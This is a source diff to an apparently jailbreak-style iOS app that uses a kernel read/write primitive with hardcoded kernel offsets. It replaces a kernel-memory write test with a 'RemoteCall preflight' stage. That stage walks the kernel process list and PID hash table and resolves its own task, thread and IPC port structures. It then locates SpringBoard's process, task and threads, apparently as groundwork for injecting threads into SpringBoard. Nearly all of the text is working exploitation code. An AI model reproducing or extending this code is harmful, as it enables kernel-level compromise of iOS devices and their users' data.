@@ -3,6 +3,8 @@
 #import <UIKit/UIKit.h>
 #import <sys/sysctl.h>
 #import <stdlib.h>
+#import <mach/mach.h>
+#import "../sources/krw/offsets_24b119_h15g.h"
 
 static NSString *SystemValue(const char *name)
 {
@@ -16,6 +18,183 @@ static NSString *SystemValue(const char *name)
         return @"?";
     }
     return [NSString stringWithUTF8String:data.bytes] ?: @"?";
+}
+
+
+static BOOL RC24KptrOK(uint64_t v)
+{
+    if (!v || (v >> 48) != 0xffff) return NO;
+    uint64_t top = v >> 32;
+    return top >= 0xffffffc0ULL && top <= 0xfffffff0ULL;
+}
+
+static uint64_t RC24Canon(uint64_t raw)
+{
+    if (!raw) return 0;
+    return (raw & RC24B119_KPTR_MASK) | RC24B119_KPTR_HIGH;
+}
+
+static BOOL RC24ReadBytes(uint64_t address, void *out, size_t len)
+{
+    for (int attempt = 0; attempt < 3; ++attempt) {
+        if (krw_kreadbuf(address, out, len) == KRWStatusOK) return YES;
+        usleep(20000);
+    }
+    return NO;
+}
+
+static BOOL RC24Read64(uint64_t address, uint64_t *out)
+{
+    uint64_t value = 0;
+    if (!RC24ReadBytes(address, &value, sizeof(value))) return NO;
+    if (out) *out = value;
+    return YES;
+}
+
+static BOOL RC24Read32(uint64_t address, uint32_t *out)
+{
+    uint32_t value = 0;
+    if (!RC24ReadBytes(address, &value, sizeof(value))) return NO;
+    if (out) *out = value;
+    return YES;
+}
+
+static BOOL RC24ReadPtr(uint64_t address, uint64_t *out)
+{
+    uint64_t raw = 0;
+    if (!RC24Read64(address, &raw)) return NO;
+    uint64_t ptr = RC24Canon(raw);
+    if (!RC24KptrOK(ptr)) return NO;
+    if (out) *out = ptr;
+    return YES;
+}
+
+static BOOL RC24ReadSMRPtr(uint64_t address, uint64_t *out)
+{
+    uint64_t ptr = 0;
+    if (!RC24ReadPtr(address, &ptr)) return NO;
+    const uint64_t bits = 2ULL << 37;
+    const uint64_t case1 = 0xFFFFFFFFFFFFC000ULL & ~bits;
+    const uint64_t case2 = 0xFFFFFFFFFFFFFFE0ULL & ~bits;
+    if ((ptr & bits) == 0) {
+        if (ptr) ptr = (ptr & case1) | bits;
+    } else {
+        ptr = (ptr & case2) | bits;
+    }
+    if (!RC24KptrOK(ptr)) return NO;
+    if (out) *out = ptr;
+    return YES;
+}
+
+static uint32_t RC24PIDHash(uint32_t pid)
+{
+    pid ^= pid >> 16;
+    pid *= UINT32_C(0x7feb352d);
+    pid ^= pid >> 15;
+    pid *= UINT32_C(0x846ca68b);
+    pid ^= pid >> 16;
+    return pid;
+}
+
+static BOOL RC24ProcComm(uint64_t proc, char *out, size_t outSize)
+{
+    if (!proc || outSize == 0) return NO;
+    uint8_t buffer[32] = {0};
+    if (!RC24ReadBytes(proc + 0x560ULL, buffer, 16)) return NO;
+    if (!RC24ReadBytes(proc + 0x570ULL, buffer + 16, 16)) {
+        // second window may be optional for short names, keep zeros
+    }
+    // p_comm begins at proc+0x56d, offset 13 into the first 16-byte window.
+    size_t n = 19;
+    if (n >= outSize) n = outSize - 1;
+    memcpy(out, buffer + 13, n);
+    out[n] = '\0';
+    return YES;
+}
+
+static BOOL RC24ProcCommMatches(uint64_t proc, const char *name)
+{
+    size_t n = strlen(name);
+    if (!n) return NO;
+    uint8_t first[16] = {0};
+    if (!RC24ReadBytes(proc + 0x560ULL, first, sizeof(first))) return NO;
+    const size_t off = 13;
+    size_t firstAvail = 16 - off; // 3
+    size_t check = n < firstAvail ? n : firstAvail;
+    if (memcmp(first + off, name, check) != 0) return NO;
+    if (n <= firstAvail) {
+        if (n < firstAvail) return first[off + n] == '\0';
+        return YES;
+    }
+    uint8_t second[16] = {0};
+    if (!RC24ReadBytes(proc + 0x570ULL, second, sizeof(second))) return NO;
+    size_t rest = n - firstAvail;
+    if (rest > sizeof(second)) return NO;
+    if (memcmp(second, name + firstAvail, rest) != 0) return NO;
+    if (rest < sizeof(second)) return second[rest] == '\0';
+    return YES;
+}
+
+static uint64_t RC24ProcByPIDHash(uint32_t pid, uint64_t slide,
+                                  void (^logLine)(NSString *))
+{
+    uint64_t descriptor = 0;
+    if (!RC24Read64(RC24B119_PID_HASH_DESCRIPTOR_STATIC + slide, &descriptor)) {
+        logLine(@"RC24 self: pid hash descriptor read failed");
+        return 0;
+    }
+    unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
+    uint64_t mask = UINT64_MAX >> shift;
+    uint64_t table = (descriptor & UINT64_C(0x0000FFFFFFFFFFFF)) |
+                     UINT64_C(0xFFFF000000000000);
+    logLine([NSString stringWithFormat:
+        @"RC24 self: pid hash desc=%#llx shift=%u table=%#llx mask=%#llx",
+        descriptor, shift, table, mask]);
+    if (!descriptor || shift < 32 || shift > 63 || mask < 7 ||
+        mask > UINT32_MAX || (mask & (mask + 1)) != 0 ||
+        !RC24KptrOK(table) || (table & 7) != 0) {
+        return 0;
+    }
+    uint64_t index = (uint64_t)RC24PIDHash(pid) & mask;
+    uint64_t link = 0;
+    if (!RC24ReadPtr(table + index * 8, &link)) return 0;
+    logLine([NSString stringWithFormat:
+        @"RC24 self: pid=%u index=%llu bucket=%#llx link=%#llx",
+        pid, index, table + index * 8, link]);
+    for (int depth = 0; depth < 16 && link; ++depth) {
+        if ((link & 7) != 0 || link < 0xa0 || !RC24KptrOK(link)) break;
+        uint32_t got = 0;
+        if (!RC24Read32(link - 0x40, &got)) break;
+        if (got == pid) return link - 0xa0;
+        uint64_t next = 0;
+        if (!RC24ReadPtr(link, &next)) break;
+        link = next;
+    }
+    return 0;
+}
+
+static uint64_t RC24ProcByAllprocWalk(uint32_t wantPID, uint64_t allproc,
+                                      int maxCount, int *outScanned,
+                                      void (^logLine)(NSString *))
+{
+    uint64_t cur = 0;
+    if (!RC24ReadPtr(allproc, &cur)) return 0;
+    int scanned = 0;
+    for (int i = 0; i < maxCount && RC24KptrOK(cur); ++i) {
+        scanned++;
+        uint32_t pid = 0;
+        if (RC24Read32(cur + RC24B119_PROC_PID, &pid) && pid == wantPID) {
+            if (outScanned) *outScanned = scanned;
+            return cur;
+        }
+        uint64_t rawNext = 0;
+        if (!RC24Read64(cur, &rawNext)) break;
+        uint64_t next = RC24Canon(rawNext);
+        if (!next || next == cur || next == allproc || !RC24KptrOK(next)) break;
+        cur = next;
+    }
+    if (outScanned) *outScanned = scanned;
+    return 0;
 }
 
 @interface TerminusViewController : UIViewController
@@ -32,7 +211,7 @@ static NSString *SystemValue(const char *name)
 - (NSString *)headerText
 {
     return [NSString stringWithFormat:
-        @"Terminus - STAGE 3 WRITE TEST\n%@ / %@\n\nOne qword write + readback + restore in reversibleScratch only. Tap RUN WRITE TEST.\n",
+        @"Terminus - STAGE 4 REMOTECALL PREFLIGHT (READ-ONLY)\n%@ / %@\n\nKernel pointers only; no writes / no thread injection. Tap RUN RC PREFLIGHT.\n",
         SystemValue("hw.machine"), SystemValue("kern.osversion")];
 }
 
@@ -58,7 +237,7 @@ static NSString *SystemValue(const char *name)
     self.runButton.tintColor = UIColor.blackColor;
     self.runButton.titleLabel.font = [UIFont monospacedSystemFontOfSize:14
                                                                weight:UIFontWeightSemibold];
-    [self.runButton setTitle:@"RUN WRITE TEST" forState:UIControlStateNormal];
+    [self.runButton setTitle:@"RUN RC PREFLIGHT" forState:UIControlStateNormal];
     [self.runButton addTarget:self action:@selector(run)
              forControlEvents:UIControlEventTouchUpInside];
 
@@ -156,9 +335,9 @@ static NSString *SystemValue(const char *name)
     self.running = YES;
     self.runButton.enabled = NO;
     self.output.text = self.headerText;
-    [self.runButton setTitle:@"INITIALIZING" forState:UIControlStateNormal];
-    [self appendStage:@"1/3  Initialize"];
-    [self append:@"Stage 3: krw_init + one qword write/readback/restore inside reversibleScratch only."];
+    [self.runButton setTitle:@"PREFLIGHT" forState:UIControlStateNormal];
+    [self appendStage:@"Stage 4  RemoteCall read-only preflight"];
+    [self append:@"No SpringBoard writes, no thread injection. KRW init + kernel pointer chain reads only."];
 
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         krw_log_block_t logger = ^(NSString *line) {
@@ -166,7 +345,7 @@ static NSString *SystemValue(const char *name)
         };
         int status = krw_init(logger);
         if (status == KRWStatusSlideStaged) {
-            [self append:@"KASLR slide staged; calling krw_init again to finish initialization."];
+            [self append:@"KASLR slide staged; calling krw_init again."];
             status = krw_init(logger);
         }
         if (status != KRWStatusOK) {
@@ -176,103 +355,201 @@ static NSString *SystemValue(const char *name)
             return;
         }
         KRWInfo info = krw_info();
-        uint64_t target = info.reversibleScratchBase;
-        if (target == 0 || info.reversibleScratchSize < sizeof(uint64_t)) {
-            [self appendStage:@"FAIL"];
-            [self append:[NSString stringWithFormat:
-                @"reversibleScratch unavailable base=%#llx size=%zu",
-                target, info.reversibleScratchSize]];
-            krw_deinit();
-            [self finish:KRWStatusNotReady];
-            return;
-        }
-        [self setRunTitle:@"TESTING"];
-        [self appendStage:@"2/3  Open acknowledged bulk session"];
+        uint64_t slide = info.kernelSlide;
+        [self setRunTitle:@"READING"];
         [self append:[NSString stringWithFormat:
-            @"krw_init OK\nkernelBase=%#llx\nkernelSlide=%#llx\ncapabilities=%#llx\nreversibleScratch=%#llx scratchSize=%zu\ntarget=%#llx (inside reserved reversibleScratch only)",
-            info.kernelBase, info.kernelSlide, info.capabilities,
-            target, info.reversibleScratchSize, target]];
+            @"krw_init OK base=%#llx slide=%#llx capabilities=%#llx",
+            info.kernelBase, slide, info.capabilities]];
 
         int beginStatus = krw_kread_bulk_session_begin();
         if (beginStatus != KRWStatusOK) {
-            NSString *beginError = [krw_last_error() copy];
+            NSString *err = [krw_last_error() copy];
             int deinitStatus = krw_deinit();
             [self appendStage:@"FAIL"];
             [self append:[NSString stringWithFormat:
-                @"bulk_session_begin failed status=%d: %@\ndeinit=%d %@",
-                beginStatus, beginError ?: @"unknown", deinitStatus,
-                krw_last_error() ?: @""]];
+                @"bulk_session_begin failed status=%d: %@ deinit=%d",
+                beginStatus, err ?: @"unknown", deinitStatus]];
             [self finish:beginStatus];
             return;
         }
 
-        [self appendStage:@"3/3  Qword write / readback / restore"];
-        uint64_t baseline = 0;
-        int baseReadStatus = krw_kreadbuf(target, &baseline, sizeof(baseline));
+        BOOL ok = YES;
+        NSString *failReason = @"";
+        uint64_t allproc = RC24B119_ALLPROC_STATIC + slide;
+        uint64_t firstProc = 0;
+        BOOL allprocOK = RC24ReadPtr(allproc, &firstProc);
         [self append:[NSString stringWithFormat:
-            @"baseline kreadbuf(%#llx) status=%d value=%#llx error=%@",
-            target, baseReadStatus, baseline, krw_last_error() ?: @""]];
-        if (baseReadStatus != KRWStatusOK) {
-            int endStatus = krw_kread_bulk_session_end();
-            int deinitStatus = krw_deinit();
-            [self appendStage:@"FAIL"];
+            @"RC24 allproc static=%#llx runtime=%#llx first=%#llx ok=%d",
+            RC24B119_ALLPROC_STATIC, allproc, firstProc, allprocOK]];
+        if (!allprocOK) { ok = NO; failReason = @"allproc read invalid"; }
+
+        uint32_t selfPID = (uint32_t)getpid();
+        uint64_t selfProc = 0;
+        if (ok) {
+            selfProc = RC24ProcByPIDHash(selfPID, slide, ^(NSString *line) {
+                [self append:line];
+            });
+            if (!selfProc) {
+                [self append:@"RC24 self: hash lookup missed; walking allproc"];
+                int scanned = 0;
+                selfProc = RC24ProcByAllprocWalk(selfPID, allproc, 512, &scanned,
+                    ^(NSString *line) { [self append:line]; });
+                [self append:[NSString stringWithFormat:
+                    @"RC24 self: allproc fallback scanned=%d proc=%#llx", scanned, selfProc]];
+            }
+        }
+        if (!selfProc || !RC24KptrOK(selfProc)) {
+            ok = NO; failReason = @"self proc not found";
+            [self append:@"RC24 self: FAIL proc not found"];
+        } else {
+            uint32_t pidCheck = 0;
+            RC24Read32(selfProc + RC24B119_PROC_PID, &pidCheck);
+            char comm[24] = {0};
+            RC24ProcComm(selfProc, comm, sizeof(comm));
             [self append:[NSString stringWithFormat:
-                @"baseline read failed; no write issued. end=%d deinit=%d", endStatus, deinitStatus]];
-            [self finish:baseReadStatus];
-            return;
+                @"RC24 self: proc=%#llx pid=%u pidCheck=%u comm='%s'",
+                selfProc, selfPID, pidCheck, comm]];
+            if (pidCheck != selfPID) { ok = NO; failReason = @"self pid mismatch"; }
         }
 
-        uint64_t testValue = 0x5354414745333231ULL; // ASCII-ish marker
-        if (testValue == baseline) testValue ^= 0x0101010101010101ULL;
-        [self append:[NSString stringWithFormat:
-            @"writing test qword=%#llx to reversibleScratch (%#llx)", testValue, target]];
-        int writeStatus = krw_kwritebuf(target, &testValue, sizeof(testValue));
-        NSString *writeError = [krw_last_error() copy];
-        [self append:[NSString stringWithFormat:
-            @"kwritebuf status=%d error=%@", writeStatus, writeError ?: @""]];
+        uint64_t selfTask = 0, procRO = 0, taskViaRO = 0, taskDirect = 0;
+        if (ok) {
+            BOOL roOK = RC24ReadPtr(selfProc + RC24B119_PROC_PROC_RO, &procRO);
+            if (roOK) RC24ReadPtr(procRO + RC24B119_PROC_RO_TASK, &taskViaRO);
+            BOOL directOK = RC24ReadPtr(selfProc + RC24B119_PROC_TASK, &taskDirect);
+            [self append:[NSString stringWithFormat:
+                @"RC24 self: procRO=%#llx roOK=%d taskViaRO=%#llx taskDirect=%#llx directOK=%d",
+                procRO, roOK, taskViaRO, taskDirect, directOK]];
+            if (RC24KptrOK(taskDirect)) selfTask = taskDirect;
+            else if (RC24KptrOK(taskViaRO)) selfTask = taskViaRO;
+            if (!RC24KptrOK(selfTask)) { ok = NO; failReason = @"self task pointer invalid"; }
+        }
 
-        uint64_t observed = 0;
-        int readStatus = krw_kreadbuf(target, &observed, sizeof(observed));
-        BOOL writeOK = writeStatus == KRWStatusOK && readStatus == KRWStatusOK &&
-            observed == testValue;
-        [self append:[NSString stringWithFormat:
-            @"readback status=%d value=%#llx expected=%#llx match=%d error=%@",
-            readStatus, observed, testValue, observed == testValue,
-            krw_last_error() ?: @""]];
+        uint64_t selfSpace = 0, selfMap = 0, selfThreadsHead = 0, selfBSD = 0;
+        if (ok) {
+            BOOL spaceOK = RC24ReadPtr(selfTask + RC24B119_TASK_ITK_SPACE, &selfSpace);
+            BOOL mapOK = RC24ReadPtr(selfTask + RC24B119_TASK_MAP, &selfMap);
+            BOOL threadsOK = RC24ReadPtr(selfTask + RC24B119_TASK_THREADS, &selfThreadsHead);
+            BOOL bsdOK = RC24ReadPtr(selfTask + RC24B119_TASK_BSD_INFO_RO, &selfBSD);
+            uint64_t guard = 0;
+            RC24Read64(selfTask + RC24B119_TASK_EXC_GUARD, &guard);
+            [self append:[NSString stringWithFormat:
+                @"RC24 self: task=%#llx space=%#llx(map=%d) map=%#llx(ok=%d) threadsHead=%#llx(ok=%d) bsdInfoRO=%#llx(ok=%d) excGuard@614=%#llx",
+                selfTask, selfSpace, spaceOK, selfMap, mapOK,
+                selfThreadsHead, threadsOK, selfBSD, bsdOK, guard]];
+            if (!spaceOK || !mapOK || !threadsOK) {
+                ok = NO; failReason = @"self task fields invalid";
+            }
+        }
 
-        [self append:[NSString stringWithFormat:
-            @"restoring baseline qword=%#llx", baseline]];
-        int restoreStatus = krw_kwritebuf(target, &baseline, sizeof(baseline));
-        NSString *restoreError = [krw_last_error() copy];
-        uint64_t observedRestore = 0;
-        int restoreReadStatus = krw_kreadbuf(target, &observedRestore, sizeof(observedRestore));
-        BOOL restoreOK = restoreStatus == KRWStatusOK &&
-            restoreReadStatus == KRWStatusOK && observedRestore == baseline;
-        [self append:[NSString stringWithFormat:
-            @"restore kwritebuf status=%d error=%@\nrestore readback status=%d value=%#llx expected=%#llx match=%d",
-            restoreStatus, restoreError ?: @"", restoreReadStatus,
-            observedRestore, baseline, observedRestore == baseline]];
+        int threadCount = 0;
+        if (ok) {
+            uint64_t headAddr = selfTask + RC24B119_TASK_THREADS;
+            uint64_t cur = selfThreadsHead;
+            for (int i = 0; i < 32 && RC24KptrOK(cur) && cur != headAddr; ++i) {
+                uint64_t tro = 0, next = 0;
+                BOOL troOK = RC24ReadPtr(cur + RC24B119_THREAD_T_TRO, &tro);
+                uint64_t troOwner = 0, troTask = 0;
+                if (troOK) {
+                    RC24ReadPtr(tro + RC24B119_THREAD_RO_OWNER, &troOwner);
+                    RC24ReadPtr(tro + RC24B119_THREAD_RO_TASK, &troTask);
+                }
+                uint32_t options = 0, ctid = 0, flags = 0;
+                uint64_t cpuData = 0;
+                RC24Read32(cur + RC24B119_THREAD_OPTIONS, &options);
+                RC24Read32(cur + RC24B119_THREAD_CTID, &ctid);
+                RC24ReadPtr(cur + RC24B119_THREAD_CPU_DATA, &cpuData);
+                RC24Read32(cur + RC24B119_THREAD_MACHINE_FLAGS, &flags);
+                BOOL nextOK = RC24ReadPtr(cur + RC24B119_THREAD_TASK_THREADS, &next);
+                if (i < 4) {
+                    [self append:[NSString stringWithFormat:
+                        @"RC24 thread[%d]: %#llx tro=%#llx(ok=%d owner=%#llx task=%#llx troTaskMatch=%d) next=%#llx(ok=%d) options=%#x ctid=%u cpuData=%#llx flags=%#x",
+                        i, cur, tro, troOK, troOwner, troTask,
+                        troTask == selfTask, next, nextOK, options, ctid, cpuData, flags]];
+                }
+                if (troOK && troTask == selfTask) threadCount++;
+                if (!nextOK) break;
+                if (next == cur || next == headAddr) break;
+                cur = next;
+            }
+            [self append:[NSString stringWithFormat:
+                @"RC24 self: thread chain scanned, matchingTaskThreads=%d", threadCount]];
+            if (threadCount == 0) { ok = NO; failReason = @"no self thread with matching thread_ro.task"; }
+        }
+
+        if (ok) {
+            mach_port_t taskPort = mach_task_self();
+            uint64_t table = 0, entry = 0, object = 0, kobject = 0;
+            BOOL tableOK = RC24ReadSMRPtr(selfSpace + RC24B119_IPC_SPACE_TABLE, &table);
+            if (tableOK) {
+                entry = table + ((uint64_t)(uint32_t)taskPort >> 8) *
+                        RC24B119_IPC_ENTRY_SIZE;
+                RC24ReadPtr(entry + RC24B119_IPC_ENTRY_OBJECT, &object);
+                if (object) RC24ReadPtr(object + RC24B119_IPC_PORT_KOBJECT, &kobject);
+            }
+            [self append:[NSString stringWithFormat:
+                @"RC24 self: ipc taskPort=0x%x space=%#llx table=%#llx(ok=%d) entry=%#llx object=%#llx kobject=%#llx taskMatch=%d",
+                taskPort, selfSpace, table, tableOK, entry, object, kobject,
+                kobject == selfTask]];
+            if (!tableOK || !object || kobject != selfTask) {
+                ok = NO; failReason = @"IPC task-port -> sense space -> entry -> port -> kobject chain failed";
+            }
+        }
+
+        // Read-only SpringBoard search via allproc comm scan (p_comm prefix first).
+        if (ok) {
+            [self append:@"RC24 SpringBoard: scanning allproc (read-only, comm match)..."];
+            uint64_t cur = firstProc;
+            uint64_t sbProc = 0;
+            int scanned = 0;
+            for (int i = 0; i < 600 && RC24KptrOK(cur); ++i) {
+                scanned++;
+                if (RC24ProcCommMatches(cur, "SpringBoard")) { sbProc = cur; break; }
+                uint64_t rawNext = 0;
+                if (!RC24Read64(cur, &rawNext)) break;
+                uint64_t next = RC24Canon(rawNext);
+                if (!next || next == cur || next == allproc || !RC24KptrOK(next)) break;
+                cur = next;
+                if ((i % 25) == 24) {
+                    [self append:[NSString stringWithFormat:
+                        @"RC24 SpringBoard: scanned=%d cur=%#llx", scanned, cur]];
+                }
+            }
+            if (sbProc) {
+                uint32_t sbPID = 0;
+                char sbComm[24] = {0};
+                RC24Read32(sbProc + RC24B119_PROC_PID, &sbPID);
+                RC24ProcComm(sbProc, sbComm, sizeof(sbComm));
+                uint64_t sbTask = 0, sbSpace = 0, sbThreads = 0;
+                BOOL sbTaskOK = RC24ReadPtr(sbProc + RC24B119_PROC_TASK, &sbTask);
+                if (sbTaskOK) {
+                    RC24ReadPtr(sbTask + RC24B119_TASK_ITK_SPACE, &sbSpace);
+                    RC24ReadPtr(sbTask + RC24B119_TASK_THREADS, &sbThreads);
+                }
+                [self append:[NSString stringWithFormat:
+                    @"RC24 SpringBoard: FOUND proc=%#llx pid=%u comm='%s' task=%#llx(ok=%d) space=%#llx threadsHead=%#llx scanned=%d",
+                    sbProc, sbPID, sbComm, sbTask, sbTaskOK, sbSpace, sbThreads, scanned]];
+                if (!RC24KptrOK(sbTask)) { ok = NO; failReason = @"SpringBoard task pointer invalid"; }
+            } else {
+                [self append:[NSString stringWithFormat:
+                    @"RC24 SpringBoard: NOT FOUND after scanning=%d", scanned]];
+                ok = NO; failReason = @"SpringBoard process not found";
+            }
+        }
 
         int endStatus = krw_kread_bulk_session_end();
-        NSString *endError = [krw_last_error() copy];
         int deinitStatus = krw_deinit();
-        NSString *deinitError = [krw_last_error() copy];
         [self append:[NSString stringWithFormat:
-            @"bulk_session_end=%d %@\ndeinit=%d %@",
-            endStatus, endError ?: @"", deinitStatus, deinitError ?: @""]];
-
-        if (writeOK && restoreOK && endStatus == KRWStatusOK && deinitStatus == KRWStatusOK) {
+            @"bulk_session_end=%d deinit=%d", endStatus, deinitStatus]];
+        if (ok && endStatus == KRWStatusOK && deinitStatus == KRWStatusOK) {
             [self appendStage:@"PASS"];
-            [self append:[NSString stringWithFormat:
-                @"WRITE TEST PASS: reversibleScratch %#llx baseline=%#llx wrote=%#llx readback=%#llx restored=%#llx; session ended cleanly.",
-                target, baseline, testValue, observed, observedRestore]];
+            [self append:@"STAGE 4 REMOTECALL PREFLIGHT PASS: read-only chain proc/proc_ro/task/thread/ipc verified on device."];
             [self finish:KRWStatusOK];
         } else {
             [self appendStage:@"FAIL"];
             [self append:[NSString stringWithFormat:
-                @"WRITE TEST FAIL: writeOK=%d restoreOK=%d end=%d deinit=%d target=%#llx baseline=%#llx test=%#llx observed=%#llx restoredObserved=%#llx",
-                writeOK, restoreOK, endStatus, deinitStatus, target,
-                baseline, testValue, observed, observedRestore]];
+                @"STAGE 4 REMOTECALL PREFLIGHT FAIL: %@ (end=%d deinit=%d)",
+                failReason, endStatus, deinitStatus]];
             [self finish:KRWStatusVerificationFailed];
         }
     });
